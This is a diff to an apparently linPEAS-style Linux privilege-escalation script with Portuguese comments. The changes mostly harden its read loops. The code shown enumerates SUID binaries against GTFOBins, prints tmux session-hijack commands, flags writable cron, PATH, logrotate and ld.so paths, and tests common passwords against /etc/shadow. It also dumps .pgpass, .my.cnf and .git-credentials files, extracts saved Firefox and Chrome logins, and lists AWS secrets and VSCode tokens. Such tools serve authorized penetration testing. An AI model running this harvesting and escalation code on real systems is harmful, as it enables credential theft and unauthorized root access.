@@ -25930,7 +25930,7 @@ done
 # ── Kernel CVEs adicionais ───────────────────────────────
 print_2title "Kernel CVEs Adicionais (2022-0185, 2022-2586, 2023-0386, 2024-1086)"
 
-KVER=${_UNAME_R:-$(uname -r 2>/dev/null)}
+KVER=${_UNAME_R:-${_UNAME_R:-$(uname -r 2>/dev/null)}}
 KMAJ=$(echo "$KVER" | cut -d. -f1)
 KMIN=$(echo "$KVER" | cut -d. -f2)
 KPATCH=$(echo "$KVER" | cut -d. -f3 | grep -oE "^[0-9]+")
@@ -26088,7 +26088,7 @@ print_2title "GTFOBins Lookup Automatico para Binarios SUID"
 GTFO_LIST="aa-exec alpine ar arj awk base32 base64 basenc bash bridge busybox bzip2 capsh cat choom chown chroot clamscan cmp column comm cp cpio cpulimit csh csplit curl cut dash date dd diff dmesg dmsetup docker dosbox ed emacs env expand expect file find flock fmt fold gawk gdb gimp grep gtester gzip hd head hexdump highlight hping3 iconv install ionice ip jjs join jq ksh ld less logsave look lsof lua make mawk more msgattrib msgcat msgconv msgfilter msgmerge msguniq mv nasm nawk nice nl nmap node nohup od openssl pdb perl pg php picojson pr printenv printf puppet python python2 python3 readelf restic rev rlwrap rsync run-parts ruby runscript rview rvim sed setarch shuf soelim sort sqlite3 ss ssh start-stop-daemon stdbuf strace strings sysctl tac tail taskset tclsh tee telnet tftp time timeout troff ul unexpand uniq unshare update-alternatives uudecode uuencode view vigr vim vimdiff vipw watch wc wget whiptail xargs xxd xz yash zip zsh"
 COMMON_SUID2="sudo|su|passwd|ping|ping6|mount|umount|fusermount|newgrp|gpasswd|chsh|chfn|at|crontab|pkexec|ssh-agent|Xorg"
 extra_info "Cruzando SUIDs encontrados com GTFOBins..."
-find / -perm -4000 -type f 2>/dev/null | grep -vE "$COMMON_SUID2" | while read suid; do
+find / -perm -4000 -type f 2>/dev/null | grep -vE "$COMMON_SUID2" | while IFS= read -r suid; do
   bin=$(basename "$suid")
   if echo "$GTFO_LIST" | grep -qw "$bin"; then
     extra_hit "GTFOBINS MATCH: $suid -- https://gtfobins.github.io/gtfobins/$bin/#suid"
@@ -26099,7 +26099,7 @@ done
 # ── Cron: verificar se interpretador e gravavel ──────────
 print_2title "Cron -- Interpretador Gravavel"
 grep -rhE "^[^#]" /etc/cron* /var/spool/cron/crontabs/* 2>/dev/null | \
-  grep -oE "/(bin|usr/bin|usr/local/bin)/[a-z0-9]+" | sort -u | while read interp; do
+  grep -oE "/(bin|usr/bin|usr/local/bin)/[a-z0-9]+" | sort -u | while IFS= read -r interp; do
   [ -f "$interp" ] && [ -w "$interp" ] && \
     extra_hit "Interpretador usado em cron E gravavel: $interp" && add_score 9 "Interpretador cron gravavel: $interp"
 done
@@ -26112,8 +26112,8 @@ for f in /home/*/.bashrc /home/*/.profile /home/*/.bash_profile \
   result=$(grep "PATH" "$f" 2>/dev/null | grep -v "^#")
   if [ -n "$result" ]; then
     extra_warn "PATH em $f:"
-    echo "$result" | while read line; do
-      echo "$line" | tr ':' '\n' | grep -v '^\$\|^$' | while read dir; do
+    echo "$result" | while IFS= read -r line; do
+      echo "$line" | tr ':' '\n' | grep -v '^\$\|^$' | while IFS= read -r dir; do
         [ -d "$dir" ] && [ -w "$dir" ] && extra_hit "Dir gravavel no PATH de $f: $dir" && \
           add_score 8 "PATH hijack: $dir em $f"
       done
@@ -26124,11 +26124,11 @@ done
 # ── Tmux / Screen session hijack ─────────────────────────
 print_2title "Tmux / Screen -- Sequestro de Sessao"
 extra_info "Sessoes tmux de outros usuarios:"
-find /tmp /run -name "tmux-*" -type d 2>/dev/null | while read d; do
+find /tmp /run -name "tmux-*" -type d 2>/dev/null | while IFS= read -r d; do
   owner=$(ls -ld "$d" 2>/dev/null | awk '{print $3}')
   if [ "$owner" != "$(whoami)" ] && [ -r "$d" ]; then
     extra_hit "Sessao tmux de $owner acessivel: $d"
-    ls "$d" 2>/dev/null | while read s; do
+    ls "$d" 2>/dev/null | while IFS= read -r s; do
       extra_hit "  tmux -S $d/$s attach"
     done
     add_score 8 "tmux session hijack: $d"
@@ -26136,22 +26136,22 @@ find /tmp /run -name "tmux-*" -type d 2>/dev/null | while read d; do
 done
 
 extra_info "Sessoes screen:"
-find /var/run/screen /tmp -name ".screen*" -o -name "screen*" 2>/dev/null | while read s; do
+find /var/run/screen /tmp -name ".screen*" -o -name "screen*" 2>/dev/null | while IFS= read -r s; do
   [ -r "$s" ] && extra_hit "Screen socket acessivel: $s" && add_score 8 "screen hijack: $s"
 done
 
 if command -v screen >/dev/null 2>&1; then
-  screen -ls 2>/dev/null | grep -v "No Sockets\|^$\|There is a screen" | while read line; do
+  screen -ls 2>/dev/null | grep -v "No Sockets\|^$\|There is a screen" | while IFS= read -r line; do
     extra_warn "Screen session: $line"
   done
 fi
 
 # ── Logrotate postrotate gravavel ────────────────────────
 print_2title "Logrotate -- Scripts postrotate/prerotate Graváveis"
-find /etc/logrotate.d /etc/logrotate.conf 2>/dev/null | while read f; do
+find /etc/logrotate.d /etc/logrotate.conf 2>/dev/null | while IFS= read -r f; do
   [ -r "$f" ] || continue
   grep -E "postrotate|prerotate|firstaction|lastaction" "$f" 2>/dev/null | \
-    grep -oE "/[a-zA-Z0-9/_.-]+" | while read script; do
+    grep -oE "/[a-zA-Z0-9/_.-]+" | while IFS= read -r script; do
     [ -f "$script" ] && [ -w "$script" ] && \
       extra_hit "Script logrotate gravavel: $script (em $f)" && add_score 8 "logrotate script gravavel"
   done
@@ -26165,7 +26165,7 @@ fi
 # ── Keytabs Kerberos ─────────────────────────────────────
 print_2title "Kerberos -- Keytabs e Tickets"
 extra_info "Keytabs encontrados:"
-timeout 20 find / -maxdepth 8 \( -name "*.keytab" -o -name "krb5.keytab" \) 2>/dev/null | while read kt; do
+timeout 20 find / -maxdepth 8 \( -name "*.keytab" -o -name "krb5.keytab" \) 2>/dev/null | while IFS= read -r kt; do
   extra_hit "Keytab: $kt"
   klist -k "$kt" 2>/dev/null | head -10
   add_score 9 "Keytab encontrado: $kt"
@@ -26173,7 +26173,7 @@ done
 
 extra_info "Tickets Kerberos ativos:"
 if command -v klist >/dev/null 2>&1; then
-  klist 2>/dev/null | grep -v "^$\|Credentials\|Valid" | while read line; do
+  klist 2>/dev/null | grep -v "^$\|Credentials\|Valid" | while IFS= read -r line; do
     extra_warn "Ticket: $line"
   done
   for ccache in /tmp/krb5cc_* /tmp/krb5* /run/user/*/krb5cc_*; do
@@ -26183,7 +26183,7 @@ fi
 
 # ── Git hooks em repos com auto-pull ─────────────────────
 print_2title "Git Hooks -- Repos com Pull Automatico ou Hooks Graváveis"
-timeout 30 find / -maxdepth 10 -name ".git" -type d -not -path "*/proc/*" 2>/dev/null | while read gitdir; do
+timeout 30 find / -maxdepth 10 -name ".git" -type d -not -path "*/proc/*" 2>/dev/null | while IFS= read -r gitdir; do
   repo=$(dirname "$gitdir")
   hookdir="$gitdir/hooks"
   [ -d "$hookdir" ] && [ -w "$hookdir" ] && \
@@ -26198,14 +26198,14 @@ done
 extra_info "Procurando git pull/fetch em crons e systemd timers:"
 grep -rh "git pull\|git fetch\|git checkout" \
   /etc/cron* /var/spool/cron/crontabs/* /etc/systemd /usr/lib/systemd 2>/dev/null | \
-  grep -v "^#" | while read line; do
+  grep -v "^#" | while IFS= read -r line; do
   extra_hit "Auto git pull/fetch detectado: $line"
   add_score 6 "auto git pull em cron/systemd"
 done
 
 # ── npm/pip hooks maliciosos ─────────────────────────────
 print_2title "npm / pip Install Hooks em Packages de Root"
-find /root /home -name "package.json" -not -path "*/node_modules/*" 2>/dev/null | while read f; do
+find /root /home -name "package.json" -not -path "*/node_modules/*" 2>/dev/null | while IFS= read -r f; do
   result=$(grep -E "preinstall|postinstall|prepublish|prepare" "$f" 2>/dev/null)
   [ -n "$result" ] && extra_warn "npm hooks em $f:" && echo "$result" | head -5
 done
@@ -26222,7 +26222,7 @@ if command -v strace >/dev/null 2>&1; then
       grep "ENOENT.*\.so" | grep -oE '"[^"]+\.so[^"]*"' | sort -u | head -5)
     if [ -n "$missing" ]; then
       extra_hit "Processo $pid ($PNAME) procura .so que nao existe:"
-      echo "$missing" | while read lib; do
+      echo "$missing" | while IFS= read -r lib; do
         libpath=$(echo "$lib" | tr -d '"')
         libdir=$(dirname "$libpath")
         [ -w "$libdir" ] 2>/dev/null && extra_hit "  Diretorio GRAVAVEL: $libdir -- criar $lib"
@@ -26235,7 +26235,7 @@ fi
 
 # ── Python __pycache__ gravavel ──────────────────────────
 print_2title "Python __pycache__ Gravavel (hijack de import)"
-timeout 20 find / -maxdepth 10 -name "__pycache__" -type d -not -path "*/proc/*" 2>/dev/null | while read pc; do
+timeout 20 find / -maxdepth 10 -name "__pycache__" -type d -not -path "*/proc/*" 2>/dev/null | while IFS= read -r pc; do
   if [ -w "$pc" ]; then
     parent=$(dirname "$pc")
     owner=$(ls -ld "$parent" 2>/dev/null | awk '{print $3}')
@@ -26266,9 +26266,9 @@ fi
 # ── Docker images com segredos em layers ─────────────────
 print_2title "Docker Images -- Segredos em Layers"
 if command -v docker >/dev/null 2>&1; then
-  docker images --format "{{.Repository}}:{{.Tag}}" 2>/dev/null | head -20 | while read img; do
+  docker images --format "{{.Repository}}:{{.Tag}}" 2>/dev/null | head -20 | while IFS= read -r img; do
     extra_info "Verificando history de $img..."
-    docker history --no-trunc "$img" 2>/dev/null | grep -iE "pass|secret|token|key|curl.*-u|wget.*--.*pass" | while read line; do
+    docker history --no-trunc "$img" 2>/dev/null | grep -iE "pass|secret|token|key|curl.*-u|wget.*--.*pass" | while IFS= read -r line; do
       extra_hit "Segredo em layer de $img: $line"
       add_score 7 "segredo em docker layer: $img"
     done
@@ -26323,7 +26323,7 @@ CACHE_COUNT=$(wc -l < "$FIND_CACHE" 2>/dev/null)
 extra_info "Cache gerado: $CACHE_COUNT arquivos interessantes"
 
 extra_info "Arquivos SUID/SGID do cache:"
-grep -E "." "$FIND_CACHE" 2>/dev/null | while read f; do
+grep -E "." "$FIND_CACHE" 2>/dev/null | while IFS= read -r f; do
   perms=$(stat -c "%a" "$f" 2>/dev/null)
   case "$perms" in
     *[4-7][0-7][0-7][0-7]) extra_warn "SUID/SGID: $f" ;;
@@ -26336,7 +26336,7 @@ rm -f "$FIND_CACHE" 2>/dev/null
 print_2title "Teste Rapido de Senhas Comuns em /etc/shadow"
 TOP_PASSWORDS="123456 password 12345678 qwerty abc123 monkey 1234567 letmein trustno1 dragon baseball iloveyou master sunshine ashley bailey passw0rd shadow 123123 654321 superman qazwsx michael football toor root admin administrator"
 if [ -r "/etc/shadow" ]; then
-  grep -v "^#\|^$\|:\*:\|:!:\|:!!" /etc/shadow | awk -F: '{print $1":"$2}' | while read entry; do
+  grep -v "^#\|^$\|:\*:\|:!:\|:!!" /etc/shadow | awk -F: '{print $1":"$2}' | while IFS= read -r entry; do
     user=$(echo "$entry" | cut -d: -f1)
     hash=$(echo "$entry" | cut -d: -f2)
     [ -z "$hash" ] && extra_hit "Usuario SEM SENHA: $user" && add_score 10 "sem senha: $user" && continue
@@ -26550,7 +26550,7 @@ fi
 # ── Correlacao /tmp gravavel + cron de root ──────────────
 print_2title "Correlacao /tmp Gravavel + Cron Root (Race Condition)"
 if [ -w "/tmp" ]; then
-  grep -rhE "^[^#].*/tmp/" /etc/cron* /var/spool/cron/crontabs/* 2>/dev/null | while read line; do
+  grep -rhE "^[^#].*/tmp/" /etc/cron* /var/spool/cron/crontabs/* 2>/dev/null | while IFS= read -r line; do
     extra_hit_f "Cron de root usa /tmp: $line"
     inc_score 7 "race condition /tmp em cron"
     script=$(echo "$line" | grep -oE "/tmp/[a-zA-Z0-9/_.-]+")
@@ -26594,7 +26594,7 @@ if command -v doas >/dev/null 2>&1; then
   extra_warn_f "doas instalado: $(command -v doas)"
   [ -r "/etc/doas.conf" ]  && cat /etc/doas.conf  | grep -v "^#\|^$"
   [ -r "/usr/local/etc/doas.conf" ] && cat /usr/local/etc/doas.conf | grep -v "^#\|^$"
-  grep -v "^#\|^$" /etc/doas.conf /usr/local/etc/doas.conf 2>/dev/null | grep -i "nopass" | while read line; do
+  grep -v "^#\|^$" /etc/doas.conf /usr/local/etc/doas.conf 2>/dev/null | grep -i "nopass" | while IFS= read -r line; do
     extra_hit_f "doas NOPASS: $line"
     inc_score 9 "doas nopass"
     add_exploit "doas $(echo $line | grep -oE '/[a-zA-Z0-9/_.-]+' | head -1)  # doas nopass"
@@ -26603,7 +26603,7 @@ fi
 
 # ── /etc/ld.so.conf.d/ inject ────────────────────────────
 print_2title "Shared Library Inject via ld.so.conf.d"
-find /etc/ld.so.conf.d/ -writable 2>/dev/null | while read f; do
+find /etc/ld.so.conf.d/ -writable 2>/dev/null | while IFS= read -r f; do
   extra_hit_f "ld.so.conf.d gravavel: $f -- criar .conf apontando para dir controlado"
   inc_score 9 "ld.so.conf.d gravavel"
   add_exploit "# Library inject via ld.so.conf.d:
@@ -26620,7 +26620,7 @@ done
 # ── dpkg/rpm hooks ───────────────────────────────────────
 print_2title "dpkg / rpm Hooks com Permissao Fraca"
 find /etc/dpkg/dpkg.cfg.d/ /var/lib/dpkg/info/ -name "*.postinst" -o \
-     -name "*.preinst" -o -name "*.postrm" 2>/dev/null | while read f; do
+     -name "*.preinst" -o -name "*.postrm" 2>/dev/null | while IFS= read -r f; do
   [ -w "$f" ] && extra_hit_f "dpkg hook gravavel: $f" && inc_score 8 "dpkg hook gravavel: $f"
 done
 
@@ -26632,7 +26632,7 @@ fi
 # ── xdg-open / update-alternatives ──────────────────────
 print_2title "update-alternatives -- Links Simbolicos Redirecionaveis"
 if command -v update-alternatives >/dev/null 2>&1; then
-  update-alternatives --list editor 2>/dev/null | while read alt; do
+  update-alternatives --list editor 2>/dev/null | while IFS= read -r alt; do
     [ -w "$alt" ] && extra_hit_f "Editor alternativo gravavel: $alt" && inc_score 6 "update-alternatives: $alt"
   done
 fi
@@ -26664,35 +26664,35 @@ fi
 # ── known_hosts / lateral movement ───────────────────────
 print_2title "Lateral Movement -- SSH known_hosts e Credenciais Salvas"
 extra_warn_f "Hosts em known_hosts de todos os usuarios:"
-find /home /root /etc/ssh -name "known_hosts" 2>/dev/null | while read f; do
+find /home /root /etc/ssh -name "known_hosts" 2>/dev/null | while IFS= read -r f; do
   [ -r "$f" ] || continue
   extra_warn_f "known_hosts: $f"
   # Extrair hostnames nao-hasheados
   grep -v "^\|#\|^$" "$f" 2>/dev/null | awk '{print $1}' | grep -v "^|" | \
-    tr ',' '\n' | sort -u | head -20 | while read host; do
+    tr ',' '\n' | sort -u | head -20 | while IFS= read -r host; do
     extra_warn_f "  Host SSH conhecido: $host"
   done
 done
 
 extra_warn_f "Arquivos ~/.pgpass (PostgreSQL):"
-find /home /root -name ".pgpass" -readable 2>/dev/null | while read f; do
+find /home /root -name ".pgpass" -readable 2>/dev/null | while IFS= read -r f; do
   extra_hit_f "pgpass: $f" && cat "$f"
 done
 
 extra_warn_f "Arquivos ~/.my.cnf (MySQL):"
-find /home /root -name ".my.cnf" -readable 2>/dev/null | while read f; do
+find /home /root -name ".my.cnf" -readable 2>/dev/null | while IFS= read -r f; do
   extra_hit_f ".my.cnf: $f" && cat "$f"
 done
 
 extra_warn_f "Arquivos ~/.git-credentials:"
-find /home /root -name ".git-credentials" -readable 2>/dev/null | while read f; do
+find /home /root -name ".git-credentials" -readable 2>/dev/null | while IFS= read -r f; do
   extra_hit_f "git-credentials: $f" && cat "$f"
 done
 
 # ── Credentials de browsers ──────────────────────────────
 print_2title "Credenciais de Browsers (Firefox / Chrome)"
 extra_warn_f "Perfis Firefox com logins.json:"
-find /home /root -path "*/firefox/*.default*" -name "logins.json" 2>/dev/null | while read f; do
+find /home /root -path "*/firefox/*.default*" -name "logins.json" 2>/dev/null | while IFS= read -r f; do
   extra_hit_f "Firefox logins: $f"
   # Passa path como argumento — evita injecao via nome de arquivo
   python3 - "$f" 2>/dev/null <<'PYEOF' | head -10
@@ -26708,7 +26708,7 @@ done
 extra_warn_f "Bases Chrome Login Data:"
 find /home /root \( -path "*/chrome/*/Login Data" -o \
   -path "*/chromium/*/Login Data" -o \
-  -path "*/.config/google-chrome/*/Login Data" \) 2>/dev/null | while read f; do
+  -path "*/.config/google-chrome/*/Login Data" \) 2>/dev/null | while IFS= read -r f; do
   extra_hit_f "Chrome Login Data: $f"
   python3 - "$f" 2>/dev/null <<'PYEOF'
 import sqlite3, sys
@@ -26731,7 +26731,7 @@ fi
 
 if [ -c "/dev/tpm0" ] || [ -c "/dev/tpmrm0" ]; then
   extra_warn_f "TPM disponivel: $(ls /dev/tpm* 2>/dev/null)"
-  ls -la /dev/tpm* 2>/dev/null | while read line; do
+  ls -la /dev/tpm* 2>/dev/null | while IFS= read -r line; do
     echo "$line" | grep -qv "^c.-------" && extra_hit_f "TPM acessivel sem restricao: $line"
   done
 fi
@@ -26750,7 +26750,7 @@ GKE_WI=$(curl -s -m 2 -H "Metadata-Flavor: Google" \
 
 extra_warn_f "AWS Secrets Manager (via credenciais IAM encontradas):"
 if command -v aws >/dev/null 2>&1; then
-  aws secretsmanager list-secrets --query 'SecretList[*].Name' 2>/dev/null | head -10 | while read s; do
+  aws secretsmanager list-secrets --query 'SecretList[*].Name' 2>/dev/null | head -10 | while IFS= read -r s; do
     extra_warn_f "Secret disponivel: $s"
   done
 fi
@@ -26800,7 +26800,7 @@ for app_token in \
 done
 
 # Tokens VSCode
-find /home /root -name "settings.json" -path "*/Code/*" 2>/dev/null | while read f; do
+find /home /root -name "settings.json" -path "*/Code/*" 2>/dev/null | while IFS= read -r f; do
   result=$(grep -iE "token|password|secret|apikey" "$f" 2>/dev/null | grep -v "^//")
   [ -n "$result" ] && extra_hit_f "VSCode settings com credencial: $f" && echo "$result" | head -5
 done
